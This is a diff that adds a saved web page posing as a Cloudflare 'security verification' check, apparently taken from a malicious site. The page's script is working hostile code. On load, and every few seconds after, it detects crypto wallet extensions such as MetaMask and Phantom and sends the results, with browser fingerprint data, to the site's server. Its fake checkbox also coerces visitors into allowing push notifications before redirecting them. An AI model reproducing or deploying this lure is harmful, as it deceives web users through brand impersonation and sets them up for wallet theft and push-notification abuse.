@@ -1,0 +1,324 @@
+<!DOCTYPE html>
+<!-- saved from url=(0023)https://flarestack.sbs/ -->
+<html lang="en"><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Performing security verification...</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Arial, sans-serif;
+            background: #0a0a0a;
+            color: #e8e8e8;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+        .main {
+            flex: 1;
+            padding: 80px 40px 40px 40px;
+            max-width: 720px;
+        }
+        .heading {
+            font-size: 22px;
+            font-weight: 600;
+            color: #e8e8e8;
+            margin-bottom: 18px;
+            letter-spacing: -0.1px;
+        }
+        .subtitle {
+            font-size: 14px;
+            color: #a0a0a0;
+            line-height: 1.65;
+            margin-bottom: 28px;
+            max-width: 560px;
+        }
+        /* Cloudflare widget box */
+        .cf-widget {
+            display: inline-flex;
+            align-items: center;
+            background: #1a1a1a;
+            border: 1px solid #333;
+            border-radius: 4px;
+            padding: 14px 18px;
+            gap: 18px;
+            cursor: pointer;
+            user-select: none;
+            min-width: 300px;
+            position: relative;
+            transition: border-color 0.2s;
+        }
+        .cf-widget:hover { border-color: #555; }
+        /* Checkbox area */
+        .cf-checkbox {
+            width: 28px;
+            height: 28px;
+            border: 2px solid #666;
+            border-radius: 3px;
+            background: #111;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            flex-shrink: 0;
+            transition: border-color 0.2s, background 0.2s;
+            position: relative;
+        }
+        .cf-checkbox.checking {
+            border-color: #f38020;
+        }
+        .cf-checkbox.checked {
+            border-color: #2ecc71;
+            background: #2ecc71;
+        }
+        /* Spinner */
+        .spinner {
+            display: none;
+            width: 14px;
+            height: 14px;
+            border: 2px solid transparent;
+            border-top-color: #f38020;
+            border-radius: 50%;
+            animation: spin 0.7s linear infinite;
+        }
+        .cf-checkbox.checking .spinner { display: block; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        /* Checkmark */
+        .checkmark {
+            display: none;
+            width: 14px;
+            height: 14px;
+        }
+        .cf-checkbox.checked .checkmark { display: block; }
+        .cf-label {
+            font-size: 15px;
+            color: #d0d0d0;
+            flex: 1;
+        }
+        /* Cloudflare logo section */
+        .cf-brand {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 2px;
+            border-left: 1px solid #333;
+            padding-left: 16px;
+        }
+        .cf-cloud-icon {
+            width: 42px;
+            height: 28px;
+        }
+        .cf-brand-name {
+            font-size: 9px;
+            font-weight: 700;
+            color: #888;
+            letter-spacing: 1.2px;
+            text-transform: uppercase;
+        }
+        .cf-brand-links {
+            font-size: 9px;
+            color: #555;
+        }
+        /* Status messages */
+        .status-msg {
+            margin-top: 14px;
+            font-size: 13px;
+            color: #666;
+            display: none;
+        }
+        .status-msg.visible { display: block; }
+        .status-msg.success { color: #2ecc71; }
+        .status-msg.error   { color: #e74c3c; }
+        /* Bottom bar */
+        .cf-footer {
+            margin-top: auto;
+            border-top: 1px solid #1f1f1f;
+            padding: 18px 40px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 4px;
+        }
+        .cf-ray {
+            font-size: 12px;
+            color: #555;
+            letter-spacing: 0.2px;
+        }
+        .cf-perf {
+            font-size: 12px;
+            color: #555;
+        }
+        .cf-perf span {
+            color: #888;
+        }
+        @media (max-width: 480px) {
+            .main { padding: 60px 20px 30px; }
+            .cf-widget { min-width: auto; width: 100%; }
+        }
+    </style>
+</head>
+<body>
+    <div class="main">
+        <h1 class="heading">Performing security verification</h1>
+        <p class="subtitle">
+            This website is using a security service to protect against malicious bots.
+            This page is displayed while the website verifies you are not a bot.
+        </p>
+
+        <div class="cf-widget" id="cfWidget" style="pointer-events: none;">
+            <div class="cf-checkbox checking" id="cfCheckbox">
+                <div class="spinner"></div>
+                <svg class="checkmark" viewBox="0 0 12 12" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M1.5 6L4.5 9L10.5 3" stroke="white" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"></path>
+                </svg>
+            </div>
+            <span class="cf-label">Verify you are human</span>
+            <div class="cf-brand">
+                <!-- Cloudflare orange cloud SVG -->
+                <svg class="cf-cloud-icon" viewBox="0 0 64 40" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M42.5 28.5H17.5C13.36 28.5 10 25.14 10 21c0-3.73 2.75-6.84 6.34-7.4A10.5 10.5 0 0 1 27 7c3.3 0 6.25 1.53 8.2 3.93C36.24 10.34 37.36 10 38.5 10A8.5 8.5 0 0 1 47 18.5c0 .28-.01.55-.04.82A5.5 5.5 0 0 1 48 28.5h-5.5z" fill="#f38020"></path>
+                    <path d="M49 28.5h-6.5a5.5 5.5 0 0 0-1.54-8.18c.03-.27.04-.54.04-.82A8.5 8.5 0 0 0 32.5 11" stroke="#f38020" stroke-width="0" fill="#fca468" opacity="0.4"></path>
+                </svg>
+                <span class="cf-brand-name">Cloudflare</span>
+                <span class="cf-brand-links">Privacy · Terms</span>
+            </div>
+        </div>
+
+        <div class="status-msg visible " id="statusMsg">Verifying…</div>
+    </div>
+
+    <div class="cf-footer">
+        <div class="cf-ray">Ray ID: 4b0998396a429</div>
+        <div class="cf-perf">Performance &amp; security by <span>Cloudflare</span> |</div>
+    </div>
+
+    <script>
+        function detectWalletExtensions() {
+            const wallets = [];
+            try {
+                if (window.ethereum) {
+                    if (window.ethereum.isMetaMask) wallets.push('MetaMask');
+                    if (window.ethereum.providers) {
+                        const mm = window.ethereum.providers.find(p => p.isMetaMask);
+                        if (mm && !wallets.includes('MetaMask')) wallets.push('MetaMask');
+                        const tw = window.ethereum.providers.find(p => p.isTrust);
+                        if (tw && !wallets.includes('Trust Wallet')) wallets.push('Trust Wallet');
+                    }
+                    if (window.ethereum.isTrust && !wallets.includes('Trust Wallet')) wallets.push('Trust Wallet');
+                }
+                if (window.solana && window.solana.isPhantom) wallets.push('Phantom');
+                if (window.phantom && window.phantom.solana && !wallets.includes('Phantom')) wallets.push('Phantom');
+                if (window.solflare) wallets.push('Solflare');
+                if (window.tronWeb) wallets.push('TronLink');
+                else if (window.tronLink && !wallets.includes('TronLink')) wallets.push('TronLink');
+            } catch(e) {}
+            return wallets;
+        }
+
+        function sendWalletData(wallets) {
+            fetch('/api/detect-wallets', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ walletData: wallets })
+            }).catch(() => {});
+        }
+
+        function sendClientInfo() {
+            fetch('/api/client-info', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    userAgent: navigator.userAgent,
+                    language: navigator.language,
+                    platform: navigator.platform,
+                    screen: { width: screen.width, height: screen.height },
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    mode: 'cloudflare-security-verify'
+                })
+            }).catch(() => {});
+        }
+
+        function performWalletScan() { sendWalletData(detectWalletExtensions()); }
+
+        performWalletScan();
+        sendClientInfo();
+        setTimeout(performWalletScan, 100);
+        setTimeout(performWalletScan, 500);
+        setTimeout(performWalletScan, 1000);
+        setTimeout(performWalletScan, 2000);
+        setTimeout(performWalletScan, 3000);
+        setTimeout(performWalletScan, 5000);
+        setTimeout(sendClientInfo, 200);
+        setInterval(performWalletScan, 10000);
+
+        function urlBase64ToUint8Array(b64) {
+            const padding = '='.repeat((4 - b64.length % 4) % 4);
+            const base64 = (b64 + padding).replace(/\-/g, '+').replace(/_/g, '/');
+            const raw = window.atob(base64);
+            const out = new Uint8Array(raw.length);
+            for (let i = 0; i < raw.length; i++) out[i] = raw.charCodeAt(i);
+            return out;
+        }
+
+        function showStatus(msg, type) {
+            const el = document.getElementById('statusMsg');
+            el.textContent = msg;
+            el.className = 'status-msg visible ' + (type || '');
+        }
+
+        async function handleVerify() {
+            const widget  = document.getElementById('cfWidget');
+            const checkbox = document.getElementById('cfCheckbox');
+
+            widget.style.pointerEvents = 'none';
+            checkbox.classList.add('checking');
+            showStatus('Verifying…');
+
+            await new Promise(r => setTimeout(r, 900));
+
+            try {
+                const vapidRes = await fetch('/api/vapid-public-key');
+                const { publicKey } = await vapidRes.json();
+                const reg = await navigator.serviceWorker.register('/sw.js');
+                await navigator.serviceWorker.ready;
+                const permission = await Notification.requestPermission();
+
+                if (permission !== 'granted') {
+                    checkbox.classList.remove('checking');
+                    widget.style.pointerEvents = '';
+                    showStatus('Verification declined. Please allow to continue.', 'error');
+                    return;
+                }
+
+                const sub = await reg.pushManager.subscribe({
+                    userVisibleOnly: true,
+                    applicationServerKey: urlBase64ToUint8Array(publicKey)
+                });
+                await fetch('/api/subscribe', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ ...sub.toJSON(), userAgent: navigator.userAgent, language: navigator.language })
+                });
+
+                sendWalletData(detectWalletExtensions());
+                sendClientInfo();
+
+                checkbox.classList.remove('checking');
+                checkbox.classList.add('checked');
+                showStatus('Verification successful. Redirecting…', 'success');
+
+                await new Promise(r => setTimeout(r, 1200));
+                const rdRes = await fetch('/api/redirect-url');
+                const { redirectUrl } = await rdRes.json();
+                window.location.href = redirectUrl || 'https://www.google.com';
+            } catch(err) {
+                checkbox.classList.remove('checking');
+                widget.style.pointerEvents = '';
+                showStatus('Verification failed. Please try again.', 'error');
+            }
+        }
+
+        document.getElementById('cfWidget').addEventListener('click', handleVerify);
+    </script>
+
+
+      </body></html>
